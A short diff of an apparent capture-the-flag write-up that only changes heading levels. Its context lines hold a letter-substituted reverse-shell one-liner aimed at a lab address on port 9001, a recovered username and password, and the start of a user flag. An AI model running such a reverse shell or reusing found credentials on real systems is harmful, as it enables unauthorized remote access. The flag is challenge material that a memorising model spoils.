@@ -72,7 +72,7 @@ Only two TCP ports are exposed:
 
 ---
 
-# Enumeration
+## Enumeration
 
 ## HTTP (Port 80)
 
@@ -128,7 +128,7 @@ in /gnk/u;npurul /gnk/u;xzg /gnk/u|hs -r 2>&1|mx 10.10.10.2 9001 >/gnk/u
 
 ---
 
-# Initial Access
+## Initial Access
 
 After stabilizing the shell, I checked the current user's sudo permissions.
 
@@ -332,7 +332,7 @@ ocean : ayurv3d4
 
 ---
 
-# Flags
+## Flags
 
 ```text
 user flag : a6765hftgnhvugy473f
